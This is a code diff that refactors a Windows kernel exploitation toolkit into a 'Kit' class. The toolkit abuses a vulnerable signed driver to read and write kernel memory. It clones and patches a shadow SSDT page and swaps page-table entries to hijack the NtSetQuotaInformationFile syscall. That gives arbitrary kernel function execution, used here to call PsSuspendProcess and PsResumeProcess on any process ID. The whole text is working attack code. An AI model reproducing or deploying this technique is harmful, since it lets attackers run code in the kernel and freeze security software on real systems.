@@ -1,10 +1,11 @@
-#include "remap.h"
+#include "kit.h"
+#include "ntdll.h"
 
-void FreezeProcess(VulnerableDriver& driver, UINT64 pid, const kerneloffsets& offsets) {
-    UINT64 target_eprocess = getprocessbypid(driver, pid, offsets);
+void Kit::FreezeProcess(UINT64 pid) {
+    UINT64 target_eprocess = getprocessbypid(pid);
 
     // pass eprocess as argument 1 for psresume/suspend. 
-    NTSTATUS status = ExecuteKernelFunction(driver, target_eprocess, 0, 0, 0, offsets.PsSuspendProcess, offsets);
+    NTSTATUS status = ExecuteKernelFunction(target_eprocess, 0, 0, 0, offsets.PsSuspendProcess);
 
     if (status == 0x00000000) {
         printf("[+] succeded in freezing. \n");
@@ -14,11 +15,11 @@ void FreezeProcess(VulnerableDriver& driver, UINT64 pid, const kerneloffsets& of
     }
 }
 
-void UnfreezeProcess(VulnerableDriver& driver, UINT64 pid, const kerneloffsets& offsets) {
-    UINT64 target_eprocess = getprocessbypid(driver, pid, offsets);
+void Kit::UnfreezeProcess(UINT64 pid) {
+    UINT64 target_eprocess = getprocessbypid(pid);
 
     // pass eprocess as argument 1
-    NTSTATUS status = ExecuteKernelFunction(driver, target_eprocess, 0, 0, 0, offsets.PsResumeProcess, offsets);
+    NTSTATUS status = ExecuteKernelFunction(target_eprocess, 0, 0, 0, offsets.PsResumeProcess);
 
     if (status == 0x00000000) {
         printf("[+] succeded in resuming. \n");
@@ -30,7 +31,7 @@ void UnfreezeProcess(VulnerableDriver& driver, UINT64 pid, const kerneloffsets& 
 
 //helper functions below here
 
-UINT64 getpteaddr(UINT64 virtualAddress, UINT64 pteBase) {
+UINT64 Kit::getpteaddr(UINT64 virtualAddress, UINT64 pteBase) {
 
 
     //basically doing assembly. heres what it looks like;
@@ -54,7 +55,7 @@ fffff806`d13276de c3              ret*/
     return pteBase + pteOffset;
 }
 
-UINT64 getbase(VulnerableDriver& driver, const kerneloffsets& offsets) {
+UINT64 Kit::getbase() {
     UINT64 ntobase = offsets.NTOSKRNLbase;
 
     UINT64 miGetPteAddr = ntobase + offsets.MiGetPteAddress;
@@ -66,10 +67,10 @@ UINT64 getbase(VulnerableDriver& driver, const kerneloffsets& offsets) {
     return pte_base;
 }
 
-NTSTATUS ExecuteKernelFunction(VulnerableDriver& driver, UINT64 arg1, UINT64 arg2, UINT64 arg3, UINT64 arg4, UINT64 target_function_rva, const kerneloffsets& offsets) {
+NTSTATUS Kit::ExecuteKernelFunction(UINT64 arg1, UINT64 arg2, UINT64 arg3, UINT64 arg4, UINT64 target_function_rva) {
     UINT64 ntobase = offsets.NTOSKRNLbase;
     UINT64 kesdt = ntobase + offsets.KeServiceDescriptorTable;
-    UINT64 ptebase = getbase(driver, offsets);
+    UINT64 ptebase = getbase();
 
     UINT64 kesdtbase = 0;
     driver.Read(&kesdtbase, kesdt, 0x8);
@@ -91,12 +92,12 @@ NTSTATUS ExecuteKernelFunction(VulnerableDriver& driver, UINT64 arg1, UINT64 arg
     UINT64 shadow_pte_addr = getpteaddr(shadow_page_va, ptebase);
 
     // clone and patch 
-    CloneSSDTPage(driver, original_page_va, shadow_page);
+    CloneSSDTPage(original_page_va, shadow_page);
     PatchShadowSSDT(ntobase, kesdtbase, entry_virtual_address, original_page_va, shadow_page, target_function_rva, sysno);
 
     // swap pte
     UINT64 orig_pte_val = 0;
-    SwapPTE(driver, original_pte_addr, shadow_pte_addr, orig_pte_val);
+    SwapPTE(original_pte_addr, shadow_pte_addr, orig_pte_val);
 
     // Get the ntdll function once
     static pNtSetQuotaInformationFile FireSyscall = (pNtSetQuotaInformationFile)GetProcAddress(GetModuleHandleA("ntdll.dll"), "NtSetQuotaInformationFile");
@@ -115,7 +116,7 @@ NTSTATUS ExecuteKernelFunction(VulnerableDriver& driver, UINT64 arg1, UINT64 arg
 
 
 
-void CloneSSDTPage(VulnerableDriver& driver, UINT64 original_page_va, void* shadow_page) {
+void Kit::CloneSSDTPage(UINT64 original_page_va, void* shadow_page) {
     for (int i = 0; i < 4096; i += 8) {
         UINT64 block = 0;
         driver.Read(&block, original_page_va + i, 0x8);
@@ -124,7 +125,7 @@ void CloneSSDTPage(VulnerableDriver& driver, UINT64 original_page_va, void* shad
     printf("[+] ssdt page cloned successfully\n");
 }
 
-void PatchShadowSSDT(UINT64 ntobase, UINT64 kesdtbase, UINT64 entry_virtual_address, UINT64 original_page_va, void* shadow_page, UINT64 target_function_rva, UINT32 sysno) {
+void Kit::PatchShadowSSDT(UINT64 ntobase, UINT64 kesdtbase, UINT64 entry_virtual_address, UINT64 original_page_va, void* shadow_page, UINT64 target_function_rva, UINT32 sysno) {
 
     // Dynamically calculate the target based on whatever RVA we passed in
     UINT64 target_function = ntobase + target_function_rva;
@@ -139,7 +140,7 @@ void PatchShadowSSDT(UINT64 ntobase, UINT64 kesdtbase, UINT64 entry_virtual_addr
     printf("[+]patched the page! target offset: 0x%llX\n", delta);
 }
 
-void SwapPTE(VulnerableDriver& driver, UINT64 original_pte_addr, UINT64 shadow_pte_addr, UINT64& orig_pte_val) {
+void Kit::SwapPTE(UINT64 original_pte_addr, UINT64 shadow_pte_addr, UINT64& orig_pte_val) {
     UINT64 shadow_pte_val = 0;
 
     driver.Read(&orig_pte_val, original_pte_addr, 0x8);
